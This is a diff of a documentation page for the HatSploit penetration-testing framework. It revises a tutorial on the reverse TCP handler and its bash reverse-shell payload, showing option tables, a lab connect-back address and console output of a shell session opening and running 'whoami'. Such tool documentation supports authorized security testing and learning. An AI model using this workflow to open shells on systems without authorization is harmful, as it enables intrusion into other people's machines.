@@ -27,54 +27,57 @@ For using payload with a module, you should not use the `use` command or somethi
  
 Module Options (exploit/generic/handler/reverse_tcp):
  
-    Option     Value                            Required    Description                           
-    ------     -----                            --------    -----------                           
-    BLINDER    no                               yes         Use Blinder.                          
-    LHOST      0.0.0.0                          yes         Local host to listen on.              
-    LPORT      8888                             yes         Local port to listen on.              
-    PAYLOAD    unix/generic/bash_reverse_tcp    yes         Payload to use.                       
-    SRVHOST    0.0.0.0                          yes         Local host to start TCP server on.    
-    SRVPORT    8888                             yes         Local port to start TCP server on.    
+    Option     Value                            Required    Description                 
+    ------     -----                            --------    -----------                 
+    BLINDER    no                               no          Use Blinder.                
+    LHOST      0.0.0.0                          yes         Local host to listen on.    
+    LPORT      8888                             yes         Local port to listen on.    
+    PAYLOAD    unix/generic/bash_reverse_tcp    yes         Payload to use.             
  
  
 Payload Options (unix/generic/bash_reverse_tcp):
  
-    Option    Value           Required    Description           
-    ------    -----           --------    -----------           
-    CBHOST    192.168.1.95    yes         Connect-back host.    
-    CBPORT    8888            yes         Connect-back port.    
+    Option    Value           Required    Description                
+    ------    -----           --------    -----------                
+    RHOST     192.168.1.95    yes         Remote host to connect.    
+    RPORT     8888            yes         Remote port to connect.    
  
 (hsf: exploit: Reverse TCP Handler)>
 ```
 
-As we can see, the module has a pre-configured payload in it - `unix/generic/bash_reverse_tcp`. `unix/generic/bash_reverse_tcp` - a payload that intended to be sent to the target after getting a reverse shell connection.
+As we can see, the module has a pre-configured payload in it - `unix/generic/bash_reverse_tcp`. `unix/generic/bash_reverse_tcp` - a payload that is intended to be sent to the target after getting a reverse shell connection.
 
 As you can see, the payload has its own options, they can be set by using the `set` command (like module options).
 
 ```
 Payload Options (unix/generic/bash_reverse_tcp):
  
-    Option    Value           Required    Description           
-    ------    -----           --------    -----------           
-    CBHOST    192.168.1.95    yes         Connect-back host.    
-    CBPORT    8888            yes         Connect-back port.
+    Option    Value           Required    Description                
+    ------    -----           --------    -----------                
+    RHOST     192.168.1.95    yes         Remote host to connect.    
+    RPORT     8888            yes         Remote port to connect.
 ```
 
 Let's run this module and wait for reverse shell connections after the connection will be accepted, the module will send our configured payload to a target.
 
 ```
 (hsf: exploit: Reverse TCP Handler)> run
-
+ 
 [*] Starting TCP listener on port 8888...
-[*] Establishing connection (127.0.0.1:49506 -> 0.0.0.0:8888)...
-[*] Sending command payload stage...  
+[*] Establishing connection (127.0.0.1:63511 -> 0.0.0.0:8888)...
+[*] Sending command payload stage...
 [*] Starting TCP listener on port 8888...
-[*] Establishing connection (192.168.1.95:49507 -> 0.0.0.0:8888)...
-[+] Shell session 0 opened at 2021-12-18 15:05:23 CET!
-[+] Exploit module completed!         
-(hsf: exploit: Reverse TCP Handler)>
+[*] Establishing connection (192.168.1.95:63512 -> 0.0.0.0:8888)...
+[+] Shell session 0 opened at 2022-02-20 16:40:28 MSK!
+[*] Interacting with session 0...
+[i] Type quit to stop interaction.
+ 
+whoami
+enty8080
+quit
+[+] Exploit module completed!
 ```
 
-As you can see, after the payload has been sent, session `0` was opened. This is an example of the `reverse_tcp` payload, it just sent a reverse TCP connection and HatSploit handled it and saved it as a session.
+As you can see, after the payload has been sent, session `0` was opened. This is an example of the `reverse_tcp` payload, it just sent a reverse TCP connection and HatSploit handled it and saved it as a session. To interact with the session again use `sessions -i 0`.
 
 Learn about sessions - [[Sessions Management]]
